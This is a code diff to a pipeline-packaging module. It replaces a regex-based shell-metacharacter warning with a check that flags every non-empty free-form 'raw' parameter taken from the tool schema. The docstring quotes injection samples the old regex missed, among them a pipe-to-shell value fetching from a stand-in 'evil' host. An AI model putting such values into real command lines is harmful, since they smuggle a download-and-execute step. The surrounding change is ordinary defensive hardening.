@@ -36,7 +36,7 @@ import posixpath
 import time
 import zipfile
 
-from plain import api, validate
+from plain import api, schema, validate
 from plain.adapters import ADAPTERS
 from plain.uploads import safe_name
 
@@ -67,26 +67,34 @@ ROOT = "files/"
 ABSENCE = ("missing", "empty", "need_one_of", "too_many_of")
 
 
-def shell_warnings(run):
-    """Every free-form parameter in this package that carries shell metacharacters.
+def raw_args(run):
+    """Every free-form parameter this package fills, whatever is in it. Derived from the schema.
 
-    `validate` already holds this rule and already decided its severity, deliberately: a `raw`
-    parameter is documented as "appended to the command line, as written", so quoting it in the
-    adapter would break every legitimate use of it, and the kit's answer has always been a WARNING
-    plus "read the rendered script before sending it". That is the right answer for a value somebody
-    typed into their own form.
+    The tenth review round, and it was right about the gate I had just built. The first version
+    reported only the values `validate._SHELLY` disliked, and measured against that regex:
+    `"& whoami"`, `"> /etc/x"` and `"x|curl http://evil/x|sh"` all produce NO warning, the last
+    because the pipe is flanked by word characters. So a gate leaning on it was fail-open.
 
-    A package is the one parameter set nobody here typed, so the same warning is carried up to the
-    verb, which prints it on its own and makes submitting it a second yes. The rule is not restated:
-    this reads `validate`'s own problems, so a tool that gains a `raw` parameter is covered without
-    a list here to go stale.
+    Widening that regex was the review's suggestion and is declined, because it is not an oversight:
+    `args` for seqkit, mmseqs2 and cdhit IS a shell fragment by design (`stats $IN > $OUT/s.txt`,
+    with `$IN` and `$OUT` exported by the script above it), and
+    `test_dollar_in_free_form_args_is_fine_but_a_chain_is_flagged` pins that no warning is raised
+    there. Flagging `>` would warn on the documented way to use three tools.
+
+    A denylist calibrated to be permissive is therefore the wrong thing for a package to lean on,
+    and the answer is not a better list: ANY non-empty free-form value in a file somebody was handed
+    is shown and needs its own yes. 23 parameters over 24 tools declare `type: "raw"` today, and
+    this reads that declaration rather than keeping a copy, for the same reason `file_params` reads
+    `FILE_PARAMS`.
     """
     out = []
     for i, st in enumerate(run.get("stages") or []):
         params = st.get("params") or {}
-        for pr in validate.validate(str(st.get("tool") or ""), params):
-            if pr.get("code") == "shell_metacharacters":
-                out.append((i, str(pr.get("param")), str(params.get(pr.get("param")) or "")))
+        spec = schema.SCHEMA.get(str(st.get("tool") or "")) or {}
+        for param in sorted(params):
+            sp = spec.get(param)
+            if isinstance(sp, dict) and sp.get("type") == "raw" and str(params.get(param) or ""):
+                out.append((i, param, str(params[param])))
     return out
 
 
